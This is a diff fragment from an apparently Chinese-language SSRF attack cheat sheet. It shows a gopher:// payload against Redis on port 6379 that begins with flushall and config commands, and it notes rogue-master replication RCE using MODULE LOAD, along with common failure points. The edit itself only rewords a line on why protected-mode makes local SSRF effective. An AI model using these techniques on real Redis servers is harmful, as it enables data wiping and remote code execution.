@@ -309,7 +309,7 @@ gopher://IP:6379/_%2A1%0D%0A%248%0D%0Aflushall%0D%0A%2A4%0D%0A%246%0D%0Aconfig%0
 - **补充**
   - 主从复制 RCE：Redis 4.x/5.x 用 `SLAVEOF` 指向恶意 master 同步数据，再用 `MODULE LOAD` 加载 `.so`（redis-rogue-server 等工具）
   - 常见失败点：Redis 以非 root 运行，写不进 `/var/spool/cron/`、`/root/.ssh/`；`CONFIG`、`SLAVEOF` 被 `rename-command` 禁用
-  - `protected-mode yes` 且未设密码、未绑定内网网卡时，只有本机能连，SSRF 打本机 6379 正合适
+  - `protected-mode yes`、没设密码、也没 bind 指定网卡时，Redis 只接受本机连接，SSRF 打本机 6379 正合适
 
 ### Tomcat（8080）
 
